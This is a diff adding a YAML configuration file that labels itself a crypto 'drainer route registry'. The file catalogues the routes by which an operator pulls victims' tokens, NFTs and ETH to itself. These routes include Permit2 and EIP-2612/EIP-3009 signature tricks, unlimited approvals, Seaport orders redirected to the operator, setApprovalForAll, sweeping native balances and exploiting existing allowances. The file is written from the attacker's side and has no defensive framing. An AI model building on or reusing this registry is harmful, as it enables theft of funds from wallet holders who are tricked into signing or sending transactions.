@@ -1,0 +1,65 @@
+# data/routes.yaml — drainer route registry.
+# requires_tx: victim must send a transaction (they pay gas).
+# requires_sig: victim only signs; operator's relayer pays gas.
+# pre_existing: neither — a live allowance already exists; operator pulls it.
+routes:
+  permit2_batch:
+    contract: permit2
+    domain_name: Permit2
+    typed_data: PermitBatch
+    requires_sig: true
+    requires_tx: false
+    spender: operator
+    amount: max_uint160
+    expiration_s: 604800
+    execute: permit2.transferFrom(owner, operator, amount, token) per token
+  permit2_single:
+    contract: permit2
+    domain_name: Permit2
+    typed_data: PermitSingle
+    requires_sig: true
+    requires_tx: false
+    execute: permit2.transferFrom(owner, operator, amount, token)
+  approve_set:
+    contract: token
+    requires_sig: false
+    requires_tx: true
+    amount: max_uint256
+    execute: token.transferFrom(owner, operator, balance)
+  eip2612:
+    contract: token
+    probe: {name: "name()", version: "version() or 1", symbol: "symbol()"}
+    requires_sig: true
+    requires_tx: false
+    execute: permit() then transferFrom()
+  eip3009:
+    contract: token
+    requires_sig: true
+    requires_tx: false
+    execute: transferWithAuthorization(owner, operator, value, validAfter, validBefore, nonce)
+  eip1271:
+    contract: victim_contract
+    requires_sig: true
+    requires_tx: false
+    execute: validateSignature() then pull
+  seaport:
+    contract: seaport
+    requires_sig: true
+    requires_tx: false
+    execute: fulfillAdvancedOrder with operator as recipient
+  set_approval_for_all:
+    contract: nft
+    requires_sig: false
+    requires_tx: true
+    execute: transferFrom(owner, operator, tokenId) per id
+  native_eth:
+    contract: none
+    requires_sig: false
+    requires_tx: true
+    execute: victim sends tx with value = balance - gas_reserve to operator
+  pre_existing:
+    contract: token
+    requires_sig: false
+    requires_tx: false
+    precheck: allowance(owner, spender) > 0
+    execute: token.transferFrom(owner, operator, allowance) for operator-controlled spenders
